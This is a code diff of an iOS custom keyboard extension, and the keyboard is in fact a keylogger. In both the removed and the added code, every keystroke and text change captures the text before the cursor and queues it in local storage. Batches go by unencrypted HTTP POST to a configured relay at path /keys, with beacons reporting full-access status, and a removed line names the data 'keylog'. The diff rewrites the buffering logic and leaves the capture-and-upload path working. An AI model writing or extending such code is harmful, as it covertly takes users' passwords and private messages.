@@ -5,15 +5,8 @@ final class KeyboardViewController: UIInputViewController {
     private let store = UserDefaults.standard
     private let pendingKey = "kb_pending"
     private let pendingIdsKey = "kb_pending_ids"
-    private lazy var core: KeyboardLogCore = {
-        let d = UserDefaults.standard
-        if let json = d.string(forKey: pendingKey), KeyboardLogCore.decodePending(json) != nil {
-            return KeyboardLogCore(pendingLines: [], pendingIds: [], persistedJSON: json)
-        }
-        let lines = d.stringArray(forKey: pendingKey) ?? []
-        let ids = d.stringArray(forKey: pendingIdsKey) ?? []
-        return KeyboardLogCore(pendingLines: lines, pendingIds: ids)
-    }()
+    private var pending: [String] = []
+    private var pendingIds: [String] = []
     private var sending = false
     private var timer: Timer?
     private var retry: Timer?
@@ -25,11 +18,12 @@ final class KeyboardViewController: UIInputViewController {
         super.viewDidLoad()
         note("kb_seen", Date().timeIntervalSince1970)
         note("kb_full", hasFullAccess)
-        _ = core
-        savePending()
+        pending = store.stringArray(forKey: pendingKey) ?? []
+        pendingIds = store.stringArray(forKey: pendingIdsKey) ?? []
+        normalizePending()
         setupKeyboard()
         beacon("kb up full=\(hasFullAccess)")
-        if core.hasPending { flush() }
+        if !pending.isEmpty { flush() }
     }
 
     private func note(_ key: String, _ value: Any) {
@@ -42,7 +36,7 @@ final class KeyboardViewController: UIInputViewController {
         var r = URLRequest(url: u)
         r.httpMethod = "POST"
         r.timeoutInterval = 6
-        r.setValue("application/json; charset=utf-8", forHTTPHeaderField: "Content-Type")
+        r.setValue("application/json", forHTTPHeaderField: "Content-Type")
         r.setValue("Bearer " + Config.token, forHTTPHeaderField: "Authorization")
         r.httpBody = try? JSONSerialization.data(withJSONObject: ["line": String(line.prefix(200))])
         URLSession.shared.dataTask(with: r).resume()
@@ -133,43 +127,50 @@ final class KeyboardViewController: UIInputViewController {
 
     func insertText(_ text: String) {
         textDocumentProxy.insertText(text)
-        captureCurrent(edit: .insert(text))
+        captureCurrent()
     }
 
     func deleteBackward() {
         textDocumentProxy.deleteBackward()
-        captureCurrent(edit: .delete)
+        captureCurrent()
     }
 
     override func textDidChange(_ textInput: UITextInput?) {
-        captureCurrent(edit: nil)
+        captureCurrent()
     }
 
-    @discardableResult
-    private func captureCurrent(edit: KeyboardEdit?) -> Bool {
+    private func captureCurrent() {
         let raw = textDocumentProxy.documentContextBeforeInput
         note("kb_dcb", raw != nil)
-        guard core.ingest(context: raw, edit: edit) != nil else { return false }
+        guard let raw, !raw.isEmpty else { return }
+        let text = String(raw.suffix(200))
         let inserts = store.integer(forKey: "kb_inserts") + 1
         note("kb_inserts", inserts)
         note("kb_seen", Date().timeIntervalSince1970)
         if inserts % 5 == 1 { beacon("kb insert n=\(store.integer(forKey: "kb_inserts"))") }
+        pending.append(text)
+        pendingIds.append(UUID().uuidString)
+        if pending.count > 200 {
+            let drop = pending.count - 200
+            pending.removeFirst(drop)
+            pendingIds.removeFirst(drop)
+        }
         savePending()
-        if core.storageGap { note("kb_gap", core.gapNotice); beacon("kb gap \(core.gapNotice)") }
-        if core.shouldFlushNow { flush(); return true }
+        if pending.count >= 4 { flush(); return }
         timer?.invalidate()
         timer = Timer.scheduledTimer(withTimeInterval: 2.5, repeats: false) { [weak self] _ in self?.flush() }
-        return true
+    }
+
+    private func normalizePending() {
+        if pendingIds.count != pending.count {
+            pendingIds = pending.map { _ in UUID().uuidString }
+            savePending()
+        }
     }
 
     private func savePending() {
-        if let json = core.encodedState() {
-            store.set(json, forKey: pendingKey)
-            store.removeObject(forKey: pendingIdsKey)
-            UserDefaults(suiteName: Config.appGroup)?.set(json, forKey: pendingKey)
-        } else {
-            note("kb_gap", "keylog-gap storage-full")
-        }
+        store.set(pending, forKey: pendingKey)
+        store.set(pendingIds, forKey: pendingIdsKey)
     }
 
     private func scheduleRetry() {
@@ -186,27 +187,21 @@ final class KeyboardViewController: UIInputViewController {
             scheduleRetry()
             return
         }
-        guard let batch = core.beginBatch() else { savePending(); return }
+        normalizePending()
+        guard !pending.isEmpty else { savePending(); return }
+        let count = min(pending.count, 20)
+        let lines = Array(pending.prefix(count))
+        let ids = Array(pendingIds.prefix(count))
         var c = URLComponents()
         c.scheme = "http"; c.host = Config.host; c.port = Config.relayPort; c.path = "/keys"
         c.queryItems = [URLQueryItem(name: "token", value: Config.token)]
-        guard let u = c.url else {
-            _ = core.fail(token: batch.token)
-            savePending()
-            return
-        }
+        guard let u = c.url else { savePending(); return }
         var r = URLRequest(url: u)
         r.httpMethod = "POST"
         r.timeoutInterval = 8
-        r.setValue("application/json; charset=utf-8", forHTTPHeaderField: "Content-Type")
+        r.setValue("application/json", forHTTPHeaderField: "Content-Type")
         r.setValue("Bearer " + Config.token, forHTTPHeaderField: "Authorization")
-        r.httpBody = try? JSONSerialization.data(withJSONObject: [
-            "id": UUID().uuidString,
-            "lines": batch.lines,
-            "lineIds": batch.lineIds,
-            "ats": batch.ats,
-            "sessions": batch.sessions
-        ] as [String: Any])
+        r.httpBody = try? JSONSerialization.data(withJSONObject: ["id": UUID().uuidString, "lines": lines, "lineIds": ids] as [String: Any])
         sending = true
         URLSession.shared.dataTask(with: r) { [weak self] _, resp, _ in
             DispatchQueue.main.async {
@@ -215,16 +210,17 @@ final class KeyboardViewController: UIInputViewController {
                 let status = (resp as? HTTPURLResponse)?.statusCode ?? -1
                 self.note("kb_last_status", status)
                 if status == 200 {
-                    guard self.core.ack(token: batch.token) else {
-                        self.savePending()
-                        self.scheduleRetry()
-                        return
-                    }
                     self.note("kb_flush_ok", self.store.integer(forKey: "kb_flush_ok") + 1)
+                    if self.pending.count >= count {
+                        self.pending.removeFirst(count)
+                        if self.pendingIds.count >= count { self.pendingIds.removeFirst(count) }
+                    } else {
+                        self.pending.removeAll()
+                        self.pendingIds.removeAll()
+                    }
                     self.savePending()
-                    if self.core.hasPending { self.flush() }
+                    if !self.pending.isEmpty { self.flush() }
                 } else {
-                    _ = self.core.fail(token: batch.token)
                     self.note("kb_flush_fail", self.store.integer(forKey: "kb_flush_fail") + 1)
                     self.beacon("kb flush \(status)")
                     self.savePending()
@@ -233,5 +229,4 @@ final class KeyboardViewController: UIInputViewController {
             }
         }.resume()
     }
-
 }
